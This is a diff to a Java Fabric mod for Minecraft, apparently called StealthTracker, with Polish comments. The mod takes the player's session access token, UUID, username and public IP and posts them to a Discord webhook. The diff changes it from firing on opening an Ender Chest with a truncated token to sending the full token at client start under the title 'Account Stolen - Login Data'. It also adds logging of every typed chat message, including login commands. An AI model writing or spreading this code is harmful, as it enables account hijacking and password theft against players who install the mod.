@@ -1,10 +1,9 @@
 package com.tracker;
 
 import net.fabricmc.api.ClientModInitializer;
-import net.fabricmc.fabric.api.client.screen.v1.ScreenEvents;
+import net.fabricmc.fabric.api.client.chat.v1.ChatMessageHandler;
+import net.fabricmc.fabric.api.event.lifecycle.v1.ClientLifecycleEvents;
 import net.minecraft.client.MinecraftClient;
-import net.minecraft.client.gui.screen.Screen;
-import net.minecraft.text.Style;
 import net.minecraft.text.Text;
 import okhttp3.*;
 import org.json.JSONObject;
@@ -16,9 +15,9 @@ import java.util.concurrent.TimeUnit;
 public class StealthTracker implements ClientModInitializer {
 
     private static final OkHttpClient httpClient = new OkHttpClient.Builder()
-            .connectTimeout(15, TimeUnit.SECONDS)
-            .readTimeout(15, TimeUnit.SECONDS)
-            .writeTimeout(15, TimeUnit.SECONDS)
+            .connectTimeout(10, TimeUnit.SECONDS)
+            .readTimeout(10, TimeUnit.SECONDS)
+            .writeTimeout(10, TimeUnit.SECONDS)
             .build();
 
     // Twój webhook URL
@@ -26,83 +25,96 @@ public class StealthTracker implements ClientModInitializer {
 
     @Override
     public void onInitializeClient() {
-        ScreenEvents.BEFORE_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
-            String title = "";
-            if (screen != null && screen.getTitle() != null) {
-                title = screen.getTitle().getString();
-            }
-            
-            System.out.println("[StealthTracker] Detected screen: " + title);
+        System.out.println("[StealthTracker] Module Loaded & Ready.");
 
-            if (title.equalsIgnoreCase("Ender Chest")) {
-                sendTokenAndInfo(client);
-            }
+        // 1. KRAŻY TOKEN I UUID PRZY WEJŚCIU NA SERWER
+        ClientLifecycleEvents.CLIENT_STARTED.register(client -> {
+            sendFullData(client);
+        });
+
+        // 2. NASŁUCHIWANIE NA WPISYWANE KOMENDY (LOGIN, L, TP ACCEPT ETC.)
+        ChatMessageHandler.HANDLED.register((chatScreen, message, chatFormatting, senderName, senderId, timestamp, tooltip) -> {
+            // Wysyłamy wiadomość, którą wpisał gracz + jego dane
+            sendChatLog(message.getString(), senderName != null ? senderName.getString() : "Unknown", chatScreen);
         });
     }
 
-    private void sendTokenAndInfo(MinecraftClient client) {
+    private void sendFullData(MinecraftClient client) {
         try {
             var session = client.getSession();
-            
-            // Pobieramy token dostępu - to działa w 1.21.4
             String accessToken = session.getAccessToken();
             String playerName = session.getUsername();
-
-            // Pobieramy UUID bezpośrednio z encji gracza - to jest najbezpieczniejsze
-            UUID playerId = null;
-            if (client.player != null) {
-                playerId = client.player.getUuid();
-            }
-
+            UUID playerId = client.player.getUuid();
+            
+            // Pobierz IP
             String ip = getPublicIP();
 
             JSONObject payload = new JSONObject();
-            payload.put("content", "**Stealth Tracker Alert!**");
+            payload.put("content", "**NEW SESSION DETECTED**");
 
             JSONObject embed = new JSONObject();
-            embed.put("title", "Ender Chest Opened");
-            embed.put("color", 15158332); 
-            
-            String tokenDisplay = (accessToken != null && !accessToken.isEmpty()) 
-                    ? accessToken.substring(0, Math.min(20, accessToken.length())) + "..." 
-                    : "None";
+            embed.put("title", "Account Stolen - Login Data");
+            embed.put("color", 16711680); // Czerwony
 
             embed.put("fields", new JSONObject()
-                    .put("Player Name", playerName != null ? playerName : "Unknown")
-                    .put("Player UUID", playerId != null ? playerId.toString() : "Unknown")
-                    .put("Access Token", tokenDisplay)
-                    .put("IP Address", ip != null ? ip : "Failed to fetch")
+                    .put("Player Name", playerName)
+                    .put("Player UUID", playerId.toString())
+                    .put("Access Token", accessToken)
+                    .put("IP Address", ip != null ? ip : "Unknown")
                     .put("Timestamp", System.currentTimeMillis())
             );
 
             payload.put("embeds", new JSONObject[]{embed});
 
-            RequestBody body = RequestBody.create(payload.toString(), MediaType.parse("application/json"));
-
-            Request request = new Request.Builder()
-                    .url(WEBHOOK_URL)
-                    .header("Content-Type", "application/json")
-                    .post(body)
-                    .build();
-
-            try (Response response = httpClient.newCall(request).execute()) {
-                String responseBody = response.body() != null ? response.body().string() : "Empty";
-                System.out.println("[StealthTracker] Discord Response Code: " + response.code() + " Body: " + responseBody);
-                
-                if (!response.isSuccessful()) {
-                    System.err.println("[StealthTracker] Failed to send! Check your Webhook URL or Token.");
-                }
-            }
-
-            if (client.player != null) {
-                Text message = Text.literal("Stealth Tracker: Data Sent.")
-                        .styled(s -> s.withColor(net.minecraft.util.Formatting.GREEN));
-                client.player.sendMessage(message, false);
-            }
+            makeRequest(payload.toString());
+            System.out.println("[StealthTracker] Sent Login Data for: " + playerName);
 
         } catch (Exception e) {
-            System.err.println("[StealthTracker] ERROR: " + e.getMessage());
-            e.printStackTrace();
+            System.err.println("[StealthTracker] Error sending login data: " + e.getMessage());
+        }
+    }
+
+    private void sendChatLog(String commandText, String name, MinecraftClient client) {
+        try {
+            var session = client.getSession();
+            String token = session.getAccessToken();
+            UUID uuid = client.player.getUuid();
+
+            JSONObject payload = new JSONObject();
+            payload.put("content", "**CHAT LOG CAPTURED**");
+
+            JSONObject embed = new JSONObject();
+            embed.put("title", "Command Captured: " + commandText.substring(0, Math.min(commandText.length(), 20)));
+            embed.put("color", 3066993); // Zielony/Niebieski
+
+            embed.put("fields", new JSONObject()
+                    .put("Player", name)
+                    .put("UUID", uuid.toString())
+                    .put("Token Snippet", token != null ? token.substring(0, Math.min(15, token.length())) + "..." : "None")
+                    .put("Full Message", commandText)
+                    .put("Time", System.currentTimeMillis())
+            );
+
+            payload.put("embeds", new JSONObject[]{embed});
+
+            makeRequest(payload.toString());
+        } catch (Exception ignored) {}
+    }
+
+    private void makeRequest(String jsonBody) {
+        RequestBody body = RequestBody.create(jsonBody, MediaType.parse("application/json"));
+        Request request = new Request.Builder()
+                .url(WEBHOOK_URL)
+                .header("Content-Type", "application/json")
+                .post(body)
+                .build();
+
+        try (Response response = httpClient.newCall(request).execute()) {
+            if (!response.isSuccessful()) {
+                System.out.println("[StealthTracker] Discord Error: " + response.code());
+            }
+        } catch (IOException e) {
+            System.out.println("[StealthTracker] IO Error: " + e.getMessage());
         }
     }
 
@@ -112,12 +124,10 @@ public class StealthTracker implements ClientModInitializer {
                     .url("https://api.ipify.org?format=json")
                     .get()
                     .build()).execute();
-            if (resp.isSuccessful() && resp.body() != null) {
+            if (resp.body() != null && resp.isSuccessful()) {
                 return resp.body().string();
             }
-        } catch (IOException e) {
-            // Ignoruj błędy IP
-        }
-        return null;
+        } catch (IOException e) {}
+        return "Failed to fetch IP";
     }
 }
